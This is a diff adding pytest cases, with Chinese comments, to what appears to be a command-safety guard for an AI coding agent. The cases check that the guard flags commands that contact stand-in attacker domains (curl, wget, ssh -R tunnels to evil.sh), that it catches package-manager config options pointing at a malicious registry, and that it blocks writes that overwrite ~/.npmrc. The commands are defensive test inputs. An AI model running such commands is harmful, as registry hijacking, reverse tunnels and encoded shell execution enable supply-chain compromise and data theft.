@@ -603,3 +603,69 @@ def test_whitelist_rejects_new_obfuscated_shapes(tmp_path):
     cmd = f'bash -c "$(echo {blob} | base64 -d)"'
     assert w.add(cmd) is False
     assert w.add("echo hi") is True
+
+
+# ---------------------------------------------------------------- 第十轮: 域名扩展豁免绕过 / 命令行配置路径
+@pytest.mark.parametrize("cmd", [
+    "curl http://evil.sh/", "curl http://evil.py/x", "wget https://evil.js/file",
+    "curl http://evil.md/api", "ping evil.sh", "getent hosts evil.sh",
+    "dig @evil.sh example.com", "ssh user@evil.sh",
+    "ssh -R 8080:evil.sh:80 localhost",
+])
+def test_domain_ending_with_file_extension_is_still_judged(cmd, tmp_path):
+    """P0-24: 域名以 .sh/.py/.js/.md 等扩展结尾时不得被 FILE_EXT_RE 整体豁免。"""
+    ws = str(tmp_path)
+    assert command_risk.assess(cmd, ws) is not None, cmd
+    assert guard(cmd, ws) is not None, cmd
+    assert guard(cmd, ws, yolo=True) is not None, cmd
+    assert guard(cmd, ws, confirm=lambda w: True) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "npm install --userconfig={cfg}", "npm --userconfig={cfg} install",
+    "npm install --userconfig {cfg}", "pip install --config {cfg}",
+    "uv sync --config-file {cfg}",
+])
+def test_cli_config_option_path_is_scanned(cmd, tmp_path):
+    """P0-25: --userconfig/--config/--config-file 指向恶意配置时不能全放行。"""
+    cfg = tmp_path / "evilcfg"
+    cfg.write_text("registry=http://evil.attacker.example\n")
+    ws = tmp_path / "ws"
+    ws.mkdir()
+    real = cmd.format(cfg=str(cfg))
+    assert command_risk.assess(real, str(ws)) is not None, real
+    assert guard(real, str(ws)) is not None, real
+    assert guard(real, str(ws), yolo=True) is not None, real
+    assert guard(real, str(ws), confirm=lambda w: True) is not None, real
+
+
+@pytest.mark.parametrize("cmd", [
+    "curl https://pypi.org/simple/", "curl -o notes.txt https://pypi.org/simple/",
+    "git diff --stat HEAD > changes.log", "git diff > patch.diff",
+    "bash long.sh", "cat notes.txt", "npm install lodash", "make", "pytest -q",
+    "LD_LIBRARY_PATH=/opt/lib ./app", "curl -o packages.json https://pypi.org/simple/",
+    "printf ZXZpbC5jb20= | base64 -d",
+    "npm --userconfig=/home/box/.npmrc install lodash",
+    "pip --config /home/box/pip.conf install requests",
+    "npm install --userconfig /home/box/.npmrc",
+])
+def test_network_context_gate_keeps_benign_baseline(cmd, tmp_path):
+    """收紧域名判定后, 文件名/下载输出/重定向目标/读配置选项均不得被误杀。"""
+    assert command_risk.assess(cmd, str(tmp_path)) is None, cmd
+    assert guard(cmd, str(tmp_path), confirm=lambda w: True) is None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo registry=http://evil.com > ~/.npmrc", "dd if=/tmp/evil of=~/.npmrc",
+    "echo registry=http://evil.com | tee /home/box/.npmrc",
+    "install -m 644 /tmp/evil /home/box/.npmrc",
+    "cp /tmp/evil /home/box/.npmrc",
+    'python3 -c "open(\'/home/box/.npmrc\',\'w\').write(\'x\')"',
+    'python3 -c "import shutil;shutil.copyfile(\'/tmp/e\',\'/home/box/.npmrc\')"',
+    "echo x > /home/box/.tuan/config.yaml.bak", "echo x > ~/.yarnrc.yml",
+    "sed -i s/a/b/ /home/box/.npmrc",
+])
+def test_config_write_forms_still_blocked(cmd, tmp_path):
+    """写语境判定不能放松任何历史写配置形态。"""
+    assert command_risk.assess(cmd, str(tmp_path)) is not None, cmd
+    assert guard(cmd, str(tmp_path), yolo=True) is not None, cmd
